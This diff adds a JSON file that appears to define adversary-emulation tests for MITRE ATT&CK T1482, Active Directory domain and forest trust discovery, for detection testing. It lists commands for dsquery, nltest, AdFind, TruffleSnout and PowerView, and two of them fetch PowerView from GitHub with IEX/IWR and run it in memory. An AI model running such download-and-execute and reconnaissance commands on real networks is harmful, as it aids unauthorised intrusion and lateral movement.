@@ -1,0 +1,55 @@
+{
+  "ID": "T1482",
+  "Title": "Domain Trust Discovery",
+  "Description": "Adversaries enumerate domain and forest trust relationships using built-in tools, PowerShell, and third-party utilities to map an Active Directory environment and identify potential lateral movement or escalation paths.",
+  "atomic_tests": [
+    {
+      "title": "Windows - Discover domain trusts with dsquery",
+      "auto_generated_guid": "4700a710-c821-4e17-a3ec-9e4c81d6845f",
+      "description": "Uses dsquery to query and display attributes of trusted domain objects in Active Directory.",
+      "command": "dsquery * -filter \"(objectClass=trustedDomain)\" -attr *\n"
+    },
+    {
+      "title": "Windows - Discover domain trusts with nltest",
+      "auto_generated_guid": "2e22641d-0498-48d2-b9ff-c71e496ccdbe",
+      "description": "Uses nltest to enumerate domain trusts and trusted domains.",
+      "command": "nltest /domain_trusts\nnltest /trusted_domains\n"
+    },
+    {
+      "title": "Powershell enumerate domains and forests",
+      "auto_generated_guid": "c58fbc62-8a62-489e-8f2d-3565d7d96f30",
+      "description": "Uses PowerView and AD PowerShell cmdlets to enumerate domain trusts, forest trusts, domain information, and administrator group membership.",
+      "command": "Import-Module \"PathToAtomicsFolder\\..\\ExternalPayloads\\PowerView.ps1\"\nGet-NetDomainTrust\nGet-NetForestTrust\nGet-ADDomain\nGet-ADGroupMember Administrators -Recursive\n([System.DirectoryServices.ActiveDirectory.Domain]::GetCurrentDomain()).GetAllTrustRelationships()\n"
+    },
+    {
+      "title": "Adfind - Enumerate Active Directory OUs",
+      "auto_generated_guid": "d1c73b96-ab87-4031-bad8-0e1b3b8bf3ec",
+      "description": "Uses AdFind to enumerate organizational units within Active Directory.",
+      "command": "\"PathToAtomicsFolder\\..\\ExternalPayloads\\AdFind.exe\" -f (objectcategory=organizationalUnit) #{optional_args}\n"
+    },
+    {
+      "title": "Adfind - Enumerate Active Directory Trusts",
+      "auto_generated_guid": "15fe436d-e771-4ff3-b655-2dca9ba52834",
+      "description": "Uses AdFind to enumerate Active Directory trust relationships.",
+      "command": "\"PathToAtomicsFolder\\..\\ExternalPayloads\\AdFind.exe\" #{optional_args} -gcb -sc trustdmp\n"
+    },
+    {
+      "title": "Get-DomainTrust with PowerView",
+      "auto_generated_guid": "f974894c-5991-4b19-aaf5-7cc2fe298c5d",
+      "description": "Downloads and loads PowerView in memory, then runs Get-DomainTrust to identify domain trusts.",
+      "command": "[Net.ServicePointManager]::SecurityProtocol = [Net.SecurityProtocolType]::Tls12\nIEX (IWR 'https://raw.githubusercontent.com/PowerShellMafia/PowerSploit/f94a5d298a1b4c5dfb1f30a246d9c73d13b22888/Recon/PowerView.ps1' -UseBasicParsing); Get-DomainTrust -Verbose\n"
+    },
+    {
+      "title": "Get-ForestTrust with PowerView",
+      "auto_generated_guid": "58ed10e8-0738-4651-8408-3a3e9a526279",
+      "description": "Downloads and loads PowerView in memory, then runs Get-ForestTrust to identify forest trusts.",
+      "command": "[Net.ServicePointManager]::SecurityProtocol = [Net.SecurityProtocolType]::Tls12\nIEX (IWR 'https://raw.githubusercontent.com/PowerShellMafia/PowerSploit/f94a5d298a1b4c5dfb1f30a246d9c73d13b22888/Recon/PowerView.ps1' -UseBasicParsing); Get-ForestTrust -Verbose\n"
+    },
+    {
+      "title": "TruffleSnout - Listing AD Infrastructure",
+      "auto_generated_guid": "ea1b4f2d-5b82-4006-b64f-f2845608a3bf",
+      "description": "Uses the TruffleSnout toolkit to enumerate forest and domain information for low-noise AD reconnaissance.",
+      "command": "\"#{trufflesnout_path}\" forest -n #{domain}\n\"#{trufflesnout_path}\" domain -n #{domain}\n"
+    }
+  ]
+}
